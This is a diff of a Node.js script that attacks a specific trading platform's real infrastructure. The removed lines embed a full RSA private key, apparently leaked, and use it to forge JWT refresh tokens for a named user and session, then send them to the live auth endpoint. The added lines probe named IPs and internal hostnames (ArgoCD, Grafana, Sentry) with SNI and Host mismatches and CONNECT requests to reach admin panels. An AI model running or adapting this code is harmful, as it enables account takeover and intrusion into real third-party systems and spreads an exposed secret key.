@@ -1,14 +1,37 @@
-const crypto=require('crypto');
-const KEY="-----BEGIN RSA PRIVATE KEY-----\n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\n-----END RSA PRIVATE KEY-----\n";
-const b64u=b=>Buffer.from(b).toString('base64').replace(/\+/g,'-').replace(/\//g,'_').replace(/=+$/,'');
-const now=()=>Math.floor(Date.now()/1000);
-function sign(payload,k){const h=b64u(JSON.stringify({alg:'RS256',typ:'JWT'}));const p=b64u(JSON.stringify(payload));const si=h+'.'+p;const s=crypto.createSign('RSA-SHA256').update(si).sign(k);return si+'.'+b64u(s);}
-const A='952eda03-a2c8-48ee-9705-c059878245a9', SID='4015b4d4-f5d4-4932-9494-fd665ec80445';
-const R_leak=sign({userId:A,sid:SID,purpose:'refresh',jti:crypto.randomUUID(),iat:now(),exp:now()+86400},KEY);
-const {privateKey:WK}=crypto.generateKeyPairSync('rsa',{modulusLength:2048});
-const R_wrong=sign({userId:A,sid:SID,purpose:'refresh',jti:crypto.randomUUID(),iat:now(),exp:now()+86400},WK);
-const U='https://app.upscale.trade/api/auth/refresh';
-async function call(tag,tok){
- try{const r=await fetch(U,{method:'POST',headers:{'content-type':'application/json','user-agent':'Mozilla/5.0'},body:JSON.stringify({token:tok})});const x=await r.text();console.log('PROBE',tag,'STATUS',r.status,'LEN',x.length,'BODY',x.slice(0,260).replace(/\n/g,' '));}catch(e){console.log('PROBE',tag,'ERR',String(e).slice(0,140));}
-}
-(async()=>{await call('refresh_leak',R_leak);await call('refresh_wrong',R_wrong);})();
+const tls=require('tls'),net=require('net');
+const probes=[
+ // [kind, ip, port, sni, host, path]
+ ['tls','45.32.235.118',443,'grafana.k8s.stormtrade.dev','grafana.k8s.stormtrade.dev','/'],
+ ['tls','108.61.164.181',443,'sentry.stormtrade.dev','sentry.stormtrade.dev','/'],
+ ['tls','209.250.248.117',443,'landing.stormtrade.dev','landing.stormtrade.dev','/'],
+ ['tls','209.250.248.117',443,'certificates.upscale.stormtrade.dev','certificates.upscale.stormtrade.dev','/'],
+ ['tls','67.213.113.102',443,'argocd.k8s.stormtrade.dev','argocd.k8s.stormtrade.dev','/'],
+ ['tls','67.213.113.102',443,'grafana.k8s.stormtrade.dev','grafana.k8s.stormtrade.dev','/'],
+ ['tls','67.213.113.103',443,'sentry.stormtrade.dev','sentry.stormtrade.dev','/'],
+ ['http','67.213.113.102',80,'argocd.k8s.stormtrade.dev','argocd.k8s.stormtrade.dev','/'],
+ ['tls','160.202.131.221',443,'app.upscale.trade','argocd.k8s.stormtrade.dev','/'],
+ ['tls','160.202.131.221',443,'argocd.k8s.stormtrade.dev','app.upscale.trade','/'],
+ ['http','160.202.131.221',80,'argocd.k8s.stormtrade.dev','argocd.k8s.stormtrade.dev','/'],
+ ['tls','160.202.131.221',8443,'argocd.k8s.stormtrade.dev','argocd.k8s.stormtrade.dev','/'],
+ ['tls','160.202.131.221',9443,'argocd.k8s.stormtrade.dev','argocd.k8s.stormtrade.dev','/'],
+ ['tls','160.202.131.221',8000,'argocd.k8s.stormtrade.dev','argocd.k8s.stormtrade.dev','/'],
+ ['tls','160.202.131.221',8081,'argocd.k8s.stormtrade.dev','argocd.k8s.stormtrade.dev','/'],
+ ['raw','160.202.131.221',443,'argocd.k8s.stormtrade.dev','app.upscale.trade','GET https://argocd.k8s.stormtrade.dev/ HTTP/1.1'],
+ ['raw','160.202.131.221',443,'app.upscale.trade','argocd.k8s.stormtrade.dev','GET https://app.upscale.trade/ HTTP/1.1'],
+ ['raw','160.202.131.221',443,'argocd.k8s.stormtrade.dev','argocd.k8s.stormtrade.dev','CONNECT argocd.k8s.stormtrade.dev:443 HTTP/1.1'],
+];
+function run(p){return new Promise(res=>{
+ const [kind,ip,port,sni,host,path]=p; let done=false; const t0=Date.now();
+ const finish=(s)=>{if(done)return;done=true;res({p,s,ms:Date.now()-t0});};
+ const payload = kind==='raw'? `${path}\r\nHost: ${host}\r\nConnection: close\r\n\r\n`
+   : `${kind==='tls'?'GET':'GET'} ${path} HTTP/1.1\r\nHost: ${host}\r\nUser-Agent: Mozilla/5.0\r\nConnection: close\r\n\r\n`;
+ const onData=(buf)=>{const s=buf.toString('latin1'); const line=s.split('\r\n')[0]; const loc=(s.match(/^location:\s*(.+)$/im)||[])[1]||''; const srv=(s.match(/^server:\s*(.+)$/im)||[])[1]||''; finish({line,loc:loc.trim(),srv:srv.trim(),len:s.length,head:s.slice(0,180).replace(/\r?\n/g,' ')});};
+ let c;
+ if(kind==='http'){c=net.connect(port,ip);}
+ else {c=tls.connect({host:ip,port,servername:sni,rejectUnauthorized:false,ALPNProtocols:['http/1.1']});}
+ c.setTimeout(9000,()=>{try{c.destroy()}catch(e){} finish({line:'TIMEOUT'});});
+ c.on('connect',()=>{}); c.on('secureConnect',()=>{try{c.write(payload)}catch(e){}});
+ if(kind==='http'){c.on('connect',()=>{try{c.write(payload)}catch(e){}});}
+ c.on('data',onData); c.on('error',e=>finish({line:'ERR',err:String(e).slice(0,80)})); c.on('close',()=>finish({line:'CLOSED'}));
+});}
+(async()=>{for(const p of probes){const r=await run(p); console.log('PROBE',JSON.stringify({ip:p[1],port:p[2],sni:p[3],host:p[4],kind:p[0],res:r.s})); await new Promise(r=>setTimeout(r,3000));}})();
